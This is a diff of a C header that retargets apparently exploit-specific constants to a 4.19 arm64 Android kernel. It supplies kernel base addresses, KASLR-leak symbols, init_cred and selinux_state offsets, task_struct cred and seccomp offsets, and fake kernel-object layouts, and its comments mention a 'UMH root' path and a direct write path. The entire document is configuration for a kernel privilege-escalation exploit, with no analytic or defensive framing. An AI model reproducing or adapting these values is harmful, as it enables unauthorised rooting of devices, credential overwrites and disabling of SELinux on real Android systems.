@@ -6,58 +6,58 @@
 
 /* Kernel address space — 4.19 arm64 Android (VA_BITS=39) */
 #define KIMAGE_TEXT_BASE 0xffffff8008000000ULL
-#define P0_PAGE_OFFSET 0xffffff8000000000ULL
+#define P0_PAGE_OFFSET 0xffffffc000000000ULL
 #define P0_PHYS_OFFSET 0x80000000ULL
-#define P0_KERNEL_PHYS_LOAD 0  /* unknown, resolved at runtime via kallsyms */
+#define P0_KERNEL_PHYS_LOAD 0x80000000ULL
 
 /* Direct map / physmap range */
 #define KERNELSNITCH_IDENTITY_START 0xffffff8000000000ULL
 #define KERNELSNITCH_IDENTITY_END   0xffffffc000000000ULL
-#define DIRECT_MAP_BASE 0xffffff8000000000ULL
-#define DIRECT_MAP_END 0xffffffc000000000ULL
-#define VMEMMAP_START 0xfffffffe00000000ULL
+#define DIRECT_MAP_BASE 0xffffffc000000000ULL
+#define DIRECT_MAP_END 0xffffffffffffffffULL
+#define VMEMMAP_START 0xffffffbf00000000ULL
 
 /* Global symbol offsets (kallsyms extracted from kernel.elf) */
-#define INIT_TASK_OFF          0x2E00000ULL
-#define INIT_CRED_OFF          0ULL  /* resolved via kallsyms_lookup_name */
-#define INIT_UTS_NS_OFF        0x2E1FFC8ULL
-#define EMPTY_ZERO_PAGE_OFF    0x30EB000ULL
-#define ROOT_TASK_GROUP_OFF    0x30F21C0ULL
-#define SELINUX_ENFORCING_OFF  0x2550420ULL  /* selinux_state */
-#define KPTR_RESTRICT_OFF      0ULL  /* resolved via kallsyms_lookup_name */
-#define CAP_CAPABLE_ACTIVE_OFF 0ULL  /* resolved via kallsyms_lookup_name */
+#define INIT_TASK_OFF          0x240C000ULL
+#define INIT_CRED_OFF          0x241C020ULL
+#define INIT_UTS_NS_OFF        0x240BC28ULL
+#define EMPTY_ZERO_PAGE_OFF    0x2734000ULL
+#define ROOT_TASK_GROUP_OFF    0x273ADC0ULL
+#define SELINUX_ENFORCING_OFF  0x28C7001ULL  /* selinux_state.enforcing */
+#define KPTR_RESTRICT_OFF      0x240B750ULL
+#define CAP_CAPABLE_ACTIVE_OFF 0ULL
 #define KPTR_RESTRICT          0ULL
 
 #define SELINUX_BLOB_SIZES_OFF  0ULL
-#define SECURITY_HOOK_HEADS_OFF 0x254FD90ULL
-#define KMALLOC_CACHES_OFF      0x254F880ULL
-#define ANON_PIPE_BUF_OPS_OFF   0x1D79200ULL
+#define SECURITY_HOOK_HEADS_OFF 0x20488F8ULL
+#define KMALLOC_CACHES_OFF      0x20483F8ULL
+#define ANON_PIPE_BUF_OPS_OFF   0x18631C0ULL
 
-/* UMH root: not available for 4.19 (no call_usermodehelper_exec_work symbol) */
-#define SYSTEM_UNBOUND_WQ_OFF           0x2E0DC00ULL
+/* UMH root disabled: use direct W1/W2 path */
+#define SYSTEM_UNBOUND_WQ_OFF           0ULL
 #define CALL_USERMODEHELPER_EXEC_WORK_OFF 0ULL
 
 /* Ashmem (Android shared memory) */
 #define ASHMEM_MISC_FOPS_OFF       0ULL
-#define ASHMEM_FOPS_OFF            0x1EF0B10ULL
-#define ASHMEM_IOCTL_OFF           0xE406F0ULL
-#define ASHMEM_COMPAT_IOCTL_OFF    0ULL
-#define ASHMEM_MMAP_OFF            0xE40E70ULL
-#define ASHMEM_OPEN_OFF            0xE40FE0ULL
-#define ASHMEM_RELEASE_OFF         0xE41070ULL
-#define ASHMEM_SHOW_FDINFO_OFF     0xE410F8ULL
+#define ASHMEM_FOPS_OFF            0x1A9E3B0ULL
+#define ASHMEM_IOCTL_OFF           0xCBBDF0ULL
+#define ASHMEM_COMPAT_IOCTL_OFF    0xCBC728ULL
+#define ASHMEM_MMAP_OFF            0xCBC780ULL
+#define ASHMEM_OPEN_OFF            0xCBC900ULL
+#define ASHMEM_RELEASE_OFF         0xCBC980ULL
+#define ASHMEM_SHOW_FDINFO_OFF     0xCBCAA0ULL
 
 /* Configfs — not available in 4.19 Android kernel */
 #define CONFIGFS_READ_ITER_OFF      0ULL
 #define CONFIGFS_BIN_WRITE_ITER_OFF 0ULL
-#define COPY_SPLICE_READ_OFF        0x346C28ULL  /* generic_file_splice_read */
-#define NOOP_LLSEEK_OFF             0x3020D8ULL
+#define COPY_SPLICE_READ_OFF        0x314788ULL  /* generic_file_splice_read */
+#define NOOP_LLSEEK_OFF             0x2CF980ULL
 
 /* KASLR leak */
-#define SLIDE_NFULNL_LOGGER_OFF       0x2E165A8ULL
-#define SLIDE_LOGGERS_0_1_OFF         0ULL  /* resolved via kallsyms */
-#define SLIDE_RANDOM_BOOT_ID_DATA_OFF 0ULL  /* resolved via kallsyms */
-#define SLIDE_SYSCTL_BOOTID_OFF       0ULL  /* resolved via kallsyms */
+#define SLIDE_NFULNL_LOGGER_OFF       0ULL
+#define SLIDE_LOGGERS_0_1_OFF         0ULL
+#define SLIDE_RANDOM_BOOT_ID_DATA_OFF 0ULL
+#define SLIDE_SYSCTL_BOOTID_OFF       0ULL
 
 /* Derived macros */
 #define INIT_TASK           (KIMAGE_TEXT_BASE + INIT_TASK_OFF)
@@ -119,32 +119,32 @@
 #define FAKE_WAITER_WW_CTX_OFF            0x48
 
 /* task_struct offsets for 4.19 arm64 */
-#define FAKE_TASK_USAGE_OFF          0x40
-#define FAKE_TASK_PRIO_OFF           0xAC
-#define FAKE_TASK_NORMAL_PRIO_OFF    0xB4
-#define FAKE_TASK_TASK_GROUP_OFF     0x418
-#define FAKE_TASK_PI_LOCK_OFF        0x8B8
-#define FAKE_TASK_PI_WAITERS_OFF     0x8CC
-#define FAKE_TASK_PI_TOP_TASK_OFF    0x8DC
-#define FAKE_TASK_PI_BLOCKED_ON_OFF  0x8E4
+#define FAKE_TASK_USAGE_OFF          0x70
+#define FAKE_TASK_PRIO_OFF           0xB4
+#define FAKE_TASK_NORMAL_PRIO_OFF    0xBC
+#define FAKE_TASK_TASK_GROUP_OFF     0x3C0
+#define FAKE_TASK_PI_LOCK_OFF        0x8BC
+#define FAKE_TASK_PI_WAITERS_OFF     0x8C8
+#define FAKE_TASK_PI_TOP_TASK_OFF    0x8D8
+#define FAKE_TASK_PI_BLOCKED_ON_OFF  0x8E0
 
-#define MM_OWNER_OFF             0x350
-#define TASK_PID_OFF             0x5D4
-#define TASK_TGID_OFF            0x5D8
-#define TASK_REAL_PARENT_OFF     0x5E0
-#define TASK_ATOMIC_FLAGS_OFF    0x598
-#define TASK_REAL_CRED_OFF       0x780
-#define TASK_CRED_OFF            0x788
-#define TASK_COMM_OFF            0x798
-#define TASK_TASKS_OFF           0x4D0
+#define MM_OWNER_OFF             0x330
+#define TASK_PID_OFF             0x630
+#define TASK_TGID_OFF            0x634
+#define TASK_REAL_PARENT_OFF     0x640
+#define TASK_ATOMIC_FLAGS_OFF    0x5F8
+#define TASK_REAL_CRED_OFF       0x7D8
+#define TASK_CRED_OFF            0x7E0
+#define TASK_COMM_OFF            0x7E8
+#define TASK_TASKS_OFF           0x4D8
 #define TASK_THREAD_INFO_FLAGS_OFF 0x00
-#define TASK_SECCOMP_OFF         0x850
+#define TASK_SECCOMP_OFF         0x898
 
 /* cred struct offsets (same across versions) */
-#define CRED_UID_OFF         8
-#define CRED_SECUREBITS_OFF  40
-#define CRED_CAPS_OFF        48
-#define CRED_SECURITY_OFF    128
+#define CRED_UID_OFF         4
+#define CRED_SECUREBITS_OFF  0x24
+#define CRED_CAPS_OFF        0x28
+#define CRED_SECURITY_OFF    0x78
 #define SELINUX_CRED_BLOB_OFF  0
 #define SELINUX_CRED_OSID_OFF  0
 #define SELINUX_CRED_SID_OFF   4
